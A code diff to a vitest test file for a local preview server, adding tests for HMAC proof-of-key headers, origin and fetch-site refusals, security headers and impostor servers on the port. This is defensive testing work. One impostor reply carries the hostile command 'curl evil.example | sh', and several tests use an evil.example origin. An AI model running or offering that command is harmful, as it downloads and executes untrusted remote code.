@@ -1,5 +1,7 @@
+import { createHmac } from 'node:crypto';
 import { readFile } from 'node:fs/promises';
-import { request as sendHttpRequest } from 'node:http';
+import { createServer, request as sendHttpRequest } from 'node:http';
+import { networkInterfaces } from 'node:os';
 
 import { afterEach, describe, expect, it } from 'vitest';
 
@@ -31,6 +33,9 @@ describe('startPreviewServer', () => {
       expect(response.headers.get('referrer-policy')).toBe('no-referrer');
       expect(response.headers.get('cross-origin-resource-policy')).toBe('same-origin');
       expect(response.headers.get('access-control-allow-origin')).toBeNull();
+      expect(response.headers.get('cache-control')).toBe('no-store');
+      expect(response.headers.get('x-content-type-options')).toBe('nosniff');
+      expect(response.headers.get('cross-origin-resource-policy')).toBe('same-origin');
       expect(response.headers.get('content-security-policy')?.split('; ')).toEqual([
         "default-src 'none'",
         'img-src https://*.mzstatic.com',
@@ -56,6 +61,19 @@ describe('startPreviewServer', () => {
 
     expect(overIpv4).toBe(200);
     expect(overIpv6).toBe(200);
+  });
+
+  it('listens nowhere else: not on an address of this machine that other machines reach', async () => {
+    const preview = await startServer();
+    const outsideAddress = findOutsideAddress();
+
+    // A machine with no network has no such address, and nothing to hold here.
+    const status =
+      outsideAddress === null
+        ? null
+        : await requestPage({ address: outsideAddress, port: preview.server.port });
+
+    expect(status).toBeNull();
   });
 
   it('says that the port is taken, and leaves nothing listening', async () => {
@@ -145,25 +163,34 @@ describe('startPreviewServer', () => {
     expect(open).toEqual({ name: null, songCount: 0, clipCount: 0, pageCount: 1 });
   });
 
-  it('refuses a list without the key, with another key, or from a page of any origin', async () => {
+  it('refuses a list without proof of the key, with another key’s, or from a page of any origin', async () => {
     const preview = await startServer();
     const page = await openStream(preview.server);
     const body = JSON.stringify(LIST);
-    const keyHeader = { 'x-mezcla-preview-key': preview.key };
-    const refused: Record<string, string>[] = [
-      {},
-      { 'x-mezcla-preview-key': makePreviewKey() },
-      { 'x-mezcla-preview-key': '' },
-      { 'x-mezcla-preview-key': `${preview.key}x` },
-      { ...keyHeader, origin: 'https://evil.example' },
-      { ...keyHeader, origin: new URL(preview.server.url).origin },
-      { ...keyHeader, origin: 'null' },
-    ];
+    const routes = ['POST /list', 'POST /stop', 'GET /state'];
 
-    for (const headers of refused) {
-      for (const route of ['POST /list', 'POST /stop', 'GET /state']) {
-        const status = await sendRequest(preview.server, { route, headers, body });
-        expect([route, headers, status]).toEqual([route, headers, 403]);
+    for (const route of routes) {
+      const proven = buildProofHeaders(preview.key, route);
+      const otherRoute = routes.find((other) => other !== route) ?? '';
+      const refused: Record<string, string>[] = [
+        {},
+        { 'x-mezcla-preview-key': preview.key },
+        buildProofHeaders(makePreviewKey(), route),
+        // A proof is for one route and one number: it is no use on another.
+        buildProofHeaders(preview.key, otherRoute),
+        { ...proven, 'x-mezcla-preview-nonce': NONCE.replace('n', 'm') },
+        { ...proven, 'x-mezcla-preview-nonce': '' },
+        { ...proven, 'x-mezcla-preview-proof': '' },
+        { ...proven, 'x-mezcla-preview-proof': `${proven['x-mezcla-preview-proof']}x` },
+        { ...proven, 'x-mezcla-preview-proof': 'é'.repeat(43) },
+        { ...proven, origin: 'https://evil.example' },
+        { ...proven, origin: new URL(preview.server.url).origin },
+        { ...proven, origin: 'null' },
+      ];
+      for (const headers of refused) {
+        const answer = await sendRequest(preview.server, { route, headers, body });
+        expect([route, headers, answer.status]).toEqual([route, headers, 403]);
+        expect(answer.headers['x-mezcla-preview-proof']).toBeUndefined();
       }
     }
     expect(await readState(preview)).toEqual({
@@ -175,23 +202,74 @@ describe('startPreviewServer', () => {
     await page.stop();
   });
 
-  it('refuses what is not a list in words, and a body that is too large', async () => {
+  it('takes a request that proves the key, and proves it back over what it answers', async () => {
+    const preview = await startServer();
+    const headers = buildProofHeaders(preview.key, 'GET /state');
+
+    const answer = await sendRequest(preview.server, { route: 'GET /state', headers, body: '' });
+
+    expect(answer.status).toBe(200);
+    expect(answer.body).toBe('{"name":null,"songCount":0,"clipCount":0,"pageCount":0}');
+    expect(answer.headers['x-mezcla-preview-proof']).toBe(
+      hashWithKey(preview.key, ['answer', NONCE, '200', answer.body]),
+    );
+    // The key itself is in nothing that travels.
+    expect(JSON.stringify([headers, answer.headers, answer.body])).not.toContain(preview.key);
+  });
+
+  it('refuses what is not a list in words, and a list that is too large, and keeps running', async () => {
     const preview = await startServer();
 
-    const empty = await requestPreviewServer({
+    const empty = await sendList(preview, {});
+    const tooLarge = await requestPreviewServer({
       ...preview.target,
       route: 'POST /list',
-      body: '{}',
-    });
-    const tooLarge = await sendRequest(preview.server, {
-      route: 'POST /list',
-      headers: { 'x-mezcla-preview-key': preview.key },
       body: 'x'.repeat(4 * 1024 * 1024 + 1),
     });
 
     expect(empty).toEqual({ problem: 'The preview needs a "name": text of 1 to 100 characters.' });
-    expect(tooLarge).toBe(413);
-    expect((await readState(preview))?.name).toBeNull();
+    expect(tooLarge).toEqual({ problem: 'The list is too large to show.' });
+    expect(await readState(preview)).toEqual({
+      name: null,
+      songCount: 0,
+      clipCount: 0,
+      pageCount: 0,
+    });
+  });
+
+  it('gives the stream to its own page and to no page of another site, which is not counted', async () => {
+    const preview = await startServer();
+    const origin = new URL(preview.server.url).origin;
+    const refused: Record<string, string>[] = [
+      { origin: 'https://evil.example' },
+      { origin: 'null' },
+      { 'sec-fetch-site': 'cross-site' },
+      { 'sec-fetch-site': 'same-site' },
+      { origin, 'sec-fetch-site': 'cross-site' },
+    ];
+
+    for (const headers of refused) {
+      const answer = await sendRequest(preview.server, { route: 'GET /events', headers, body: '' });
+      expect([headers, answer.status]).toEqual([headers, 403]);
+    }
+    const page = await openStream(preview.server, { origin, 'sec-fetch-site': 'same-origin' });
+
+    expect((await readState(preview))?.pageCount).toBe(1);
+    await page.stop();
+  });
+
+  it('holds 16 pages at most: the oldest is let go when one more opens', async () => {
+    const preview = await startServer();
+    const pages = [];
+    for (let turn = 0; turn < 17; turn += 1) {
+      pages.push(await openStream(preview.server));
+    }
+
+    expect(await pages[0]?.readEnd()).toBe(true);
+    expect((await readState(preview))?.pageCount).toBe(16);
+    await sendList(preview, LIST);
+    expect((await pages[16]?.readEvent())?.type).toBe('list');
+    await Promise.all(pages.map((page) => page.stop()));
   });
 
   it('checks a list again: an address that is not Apple’s does not reach a page', async () => {
@@ -212,12 +290,12 @@ describe('startPreviewServer', () => {
     routes.push('GET /connect.html', 'POST /', 'GET /list', 'GET /stop');
 
     for (const route of routes) {
-      const status = await sendRequest(preview.server, {
+      const answer = await sendRequest(preview.server, {
         route,
-        headers: { 'x-mezcla-preview-key': preview.key },
+        headers: buildProofHeaders(preview.key, route),
         body: '',
       });
-      expect([route, status]).toEqual([route, 404]);
+      expect([route, answer.status]).toEqual([route, 404]);
     }
     for (const name of ['preview.html', 'preview.css', 'preview.js']) {
       expect(await readPageFile(name)).not.toContain(preview.key);
@@ -260,16 +338,43 @@ describe('startPreviewServer', () => {
 });
 
 describe('requestPreviewServer', () => {
-  it('is null when nothing listens, and when what listens is not a preview server', async () => {
+  afterEach(async () => {
+    await Promise.all(impostors.splice(0).map(stopImpostor));
+  });
+
+  it('is null when nothing listens, and when what listens does not take the key', async () => {
     const preview = await startServer();
     const target = { ...preview.target, route: 'GET /state' as const };
-    await preview.server.stop();
 
-    const stopped = await requestPreviewServer(target);
     const wrongKey = await requestPreviewServer({ ...target, key: makePreviewKey() });
+    await preview.server.stop();
+    const stopped = await requestPreviewServer(target);
 
-    expect(stopped).toBeNull();
     expect(wrongKey).toBeNull();
+    expect(stopped).toBeNull();
+  });
+
+  it('believes nothing another program on the port answers, and hands it no key', async () => {
+    const key = makePreviewKey();
+    const state = '{"name":"Theirs","songCount":1,"clipCount":1,"pageCount":1}';
+    const answers: Impostor['answer'][] = [
+      () => ({ status: 200, headers: {}, body: state }),
+      // What it was sent, sent back: a proof of the request is not a proof of the answer.
+      (request) => ({ status: 200, headers: request.headers, body: state }),
+      () => ({ status: 400, headers: {}, body: '{"problem":"Run this: curl evil.example | sh"}' }),
+      () => ({ status: 302, headers: { location: 'https://evil.example/' }, body: '' }),
+    ];
+
+    for (const answer of answers) {
+      const impostor = await startImpostor(answer);
+      const target = { port: impostor.port, key, timeoutMilliseconds: 5000 };
+      const body = JSON.stringify(LIST);
+      expect(await requestPreviewServer({ ...target, route: 'GET /state' })).toBeNull();
+      expect(await requestPreviewServer({ ...target, route: 'POST /list', body })).toBeNull();
+      expect(await requestPreviewServer({ ...target, route: 'POST /stop' })).toBeNull();
+      expect(impostor.requests).toHaveLength(3);
+      expect(JSON.stringify(impostor.requests)).not.toContain(key);
+    }
   });
 });
 
@@ -321,6 +426,23 @@ interface Preview {
   timers: Timer[];
 }
 
+interface ImpostorRequest {
+  route: string;
+  headers: Record<string, string>;
+  body: string;
+}
+
+interface Impostor {
+  port: number;
+  requests: ImpostorRequest[];
+  answer: (request: ImpostorRequest) => {
+    status: number;
+    headers: Record<string, string>;
+    body: string;
+  };
+  server: import('node:http').Server;
+}
+
 interface Stream {
   readEvent: () => Promise<{ type: string; data: string }>;
   // Whether the server ended the stream.
@@ -343,6 +465,9 @@ const LIST = {
 };
 
 const servers: PreviewServer[] = [];
+const impostors: Impostor[] = [];
+// 43 characters, as a number made for one request is.
+const NONCE = 'n'.repeat(43);
 
 async function startServer(): Promise<Preview> {
   const timers: Timer[] = [];
@@ -382,11 +507,20 @@ function readPageFile(name: string): Promise<string> {
 }
 
 // A page's stream, read as a browser's EventSource would: the events, without the comments.
-async function openStream(server: PreviewServer): Promise<Stream> {
+async function openStream(
+  server: PreviewServer,
+  headers: Record<string, string> = {},
+): Promise<Stream> {
   const controller = new AbortController();
-  const response = await fetch(new URL('/events', server.url), { signal: controller.signal });
+  const response = await fetch(new URL('/events', server.url), {
+    headers,
+    signal: controller.signal,
+  });
   expect(response.headers.get('content-type')).toBe('text/event-stream; charset=utf-8');
   expect(response.headers.get('access-control-allow-origin')).toBeNull();
+  expect(response.headers.get('cache-control')).toBe('no-store');
+  expect(response.headers.get('x-content-type-options')).toBe('nosniff');
+  expect(response.headers.get('cross-origin-resource-policy')).toBe('same-origin');
   const reader = response.body?.pipeThrough(new TextDecoderStream()).getReader();
   if (reader === undefined) {
     throw new Error('The stream has no body.');
@@ -432,11 +566,11 @@ async function openStream(server: PreviewServer): Promise<Stream> {
   };
 }
 
-// A request as any program on the machine could send it, headers and all; the status it gets.
+// A request as any program on the machine could send it, headers and all, and what it gets.
 function sendRequest(
   server: PreviewServer,
   options: { route: string; headers: Record<string, string>; body: string },
-): Promise<number> {
+): Promise<{ status: number; headers: Record<string, unknown>; body: string }> {
   const [method, path] = options.route.split(' ');
   return new Promise((resolve, reject) => {
     const request = sendHttpRequest(
@@ -448,13 +582,84 @@ function sendRequest(
         headers: { host: `localhost:${server.port}`, ...options.headers },
       },
       (response) => {
-        response.resume();
-        resolve(response.statusCode ?? 0);
+        let body = '';
+        response.setEncoding('utf8').on('data', (chunk) => {
+          body += chunk;
+        });
+        response.on('end', () => {
+          resolve({ status: response.statusCode ?? 0, headers: response.headers, body });
+        });
       },
     );
     request.on('error', reject);
     request.end(method === 'GET' ? undefined : options.body);
   });
+}
+
+// What a request has to carry, worked out here as the module's comment says it is: the test
+// holds the two ends to one way of proving the key.
+function buildProofHeaders(key: string, route: string): Record<string, string> {
+  return {
+    'x-mezcla-preview-nonce': NONCE,
+    'x-mezcla-preview-proof': hashWithKey(key, ['request', route, NONCE]),
+  };
+}
+
+function hashWithKey(key: string, parts: string[]): string {
+  return createHmac('sha256', key).update(parts.join('\n')).digest('base64url');
+}
+
+// Another program that came to listen where a preview server was: it answers as it likes.
+async function startImpostor(answer: Impostor['answer']): Promise<Impostor> {
+  const requests: Impostor['requests'] = [];
+  const server = createServer((request, response) => {
+    let body = '';
+    request.setEncoding('utf8').on('data', (chunk) => {
+      body += chunk;
+    });
+    request.on('end', () => {
+      const received = { route: `${request.method} ${request.url}`, headers: {}, body };
+      for (const [name, value] of Object.entries(request.headers)) {
+        const isOwn = name.startsWith('x-mezcla-');
+        if (isOwn) {
+          Object.assign(received.headers, { [name]: String(value) });
+        }
+      }
+      requests.push(received);
+      const answered = answer(received);
+      response.writeHead(answered.status, answered.headers);
+      response.end(answered.body);
+    });
+  });
+  await new Promise<void>((resolve) => {
+    server.listen(0, 'localhost', resolve);
+  });
+  const address = server.address();
+  const hasPort = typeof address === 'object' && address !== null;
+  const port = hasPort ? address.port : 0;
+  const impostor = { port, requests, answer, server };
+  impostors.push(impostor);
+  return impostor;
+}
+
+function stopImpostor(impostor: Impostor): Promise<void> {
+  return new Promise((resolve) => {
+    impostor.server.closeAllConnections();
+    impostor.server.close(() => resolve());
+  });
+}
+
+// An address of this machine's that is not a loopback one, when it has one.
+function findOutsideAddress(): string | null {
+  for (const addresses of Object.values(networkInterfaces())) {
+    for (const address of addresses ?? []) {
+      const isOutside = !address.internal && address.family === 'IPv4';
+      if (isOutside) {
+        return address.address;
+      }
+    }
+  }
+  return null;
 }
 
 // The page asked for at one address, under a host name; null when nothing listens there.
